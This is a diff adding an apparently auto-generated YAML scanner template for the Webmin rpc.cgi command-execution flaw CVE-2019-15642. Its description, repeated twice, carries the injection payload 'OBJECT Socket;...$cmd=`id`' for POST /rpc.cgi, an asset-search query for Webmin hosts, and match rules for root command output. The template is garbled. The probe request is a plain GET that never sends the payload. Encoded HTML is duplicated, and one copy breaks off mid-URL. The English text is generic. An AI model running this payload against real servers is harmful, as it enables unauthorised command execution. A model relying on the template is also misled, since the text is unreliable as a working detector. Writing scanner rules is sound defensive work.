@@ -1,0 +1,148 @@
+Id:
+VulnIde: 'vuln-Tss-6131'
+Name: 'Webmin rpc.cgi 后台远程命令执行漏洞 CVE-2019-15642'
+CVEId: 'CVE-2019-15642'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/sysinfo.cgi?xnavigation=1'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Webmin rpc.cgi 后台远程命令执行漏洞 CVE-2019-15642
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EWebmin rpc.cgi 后台远程命令执行漏洞 CVE-2019-15642%3C/h1%3E
+  %3Ch2%3E漏洞描述%3C/h2%3E
+  %3Cp%3EWebmin是一套基于Web的用于类Unix操作系统中的系统管理工具。 Webmin 1.920及之前版本中的rpc.cgi文件存在安全漏洞。攻击者可借助特制的对象名称利用该漏洞执行代码。%3C/p%3E
+  %3Ch2%3E漏洞影响%3C/h2%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EWebmin < 1.920
+  %3C/pre%3E
+  %3Ch2%3E网络测绘%3C/h2%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Eapp="webmin"
+  %3C/pre%3E
+  %3Ch2%3E漏洞复现%3C/h2%3E
+  %3Cp%3E登录页面%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240629/1719664663932938.png" alt="image"%3E%3C/p%3E
+  %3Cp%3E登录后发送请求包%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /rpc.cgi 
+  Referer: https://xxx.xxx.xxx.xxx/sysinfo.cgi?xnavigation=1
+  OBJECT Socket;print "Content-Type: text/plain\n\n";$cmd=`id`;print "$cmd\n\n";
+  %3C/pre%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240629/1719664664166494.png" alt="image"%3E%3C/p%3E
+  # Webmin rpc.cgi 后台远程命令执行漏洞 CVE-2019-15642
+  ## 漏洞描述
+  Webmin是一套基于Web的用于类Unix操作系统中的系统管理工具。 Webmin 1.920及之前版本中的rpc.cgi文件存在安全漏洞。攻击者可借助特制的对象名称利用该漏洞执行代码。
+  ## 漏洞影响
+  ```
+  Webmin < 1.920
+  ```
+  ## 网络测绘
+  ```
+  app="webmin"
+  ```
+  ## 漏洞复现
+  登录页面
+  ![image](https://poc.xsssql.com/ueditor/php/upload/image/20240629/1719664663932938.png)
+  登录后发送请求包
+  ```
+  POST /rpc.cgi 
+  Referer: https://xxx.xxx.xx
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-11629）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=111629
+  https://poc.xsssql.com/ueditor/php/upload/image/20240629/1719664663932938.png
+  https://poc.xsssql.com/ueditor/php/upload/image/20240629/1719664664166494.png
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Webmin rpc.cgi 后台远程命令执行漏洞 CVE-2019-15642
+    Description: |
+      【语料描述】Webmin rpc.cgi 后台远程命令执行漏洞 CVE-2019-15642
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EWebmin rpc.cgi 后台远程命令执行漏洞 CVE-2019-15642%3C/h1%3E
+      %3Ch2%3E漏洞描述%3C/h2%3E
+      %3Cp%3EWebmin是一套基于Web的用于类Unix操作系统中的系统管理工具。 Webmin 1.920及之前版本中的rpc.cgi文件存在安全漏洞。攻击者可借助特制的对象名称利用该漏洞执行代码。%3C/p%3E
+      %3Ch2%3E漏洞影响%3C/h2%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EWebmin < 1.920
+      %3C/pre%3E
+      %3Ch2%3E网络测绘%3C/h2%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Eapp="webmin"
+      %3C/pre%3E
+      %3Ch2%3E漏洞复现%3C/h2%3E
+      %3Cp%3E登录页面%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240629/1719664663932938.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E登录后发送请求包%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /rpc.cgi 
+      Referer: https://xxx.xxx.xxx.xxx/sysinfo.cgi?xnavigation=1
+      OBJECT Socket;print "Content-Type: text/plain\n\n";$cmd=`id`;print "$cmd\n\n";
+      %3C/pre%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240629/1719664664166494.png" alt="image"%3E%3C/p%3E
+      # Webmin rpc.cgi 后台远程命令执行漏洞 CVE-2019-15642
+      ## 漏洞描述
+      Webmin是一套基于Web的用于类Unix操作系统中的系统管理工具。 Webmin 1.920及之前版本中的rpc.cgi文件存在安全漏洞。攻击者可借助特制的对象名称利用该漏洞执行代码。
+      ## 漏洞影响
+      ```
+      Webmin < 1.920
+      ```
+      ## 网络测绘
+      ```
+      app="webmin"
+      ```
+      ## 漏洞复现
+      登录页面
+      ![image](https://poc.xsssql.com/ueditor/php/upload/image/20240629/1719664663932938.png)
+      登录后发送请求包
+      ```
+      POST /rpc.cgi 
+      Referer: https://xxx.xxx.xx
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-11629）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-11629)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-11629). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
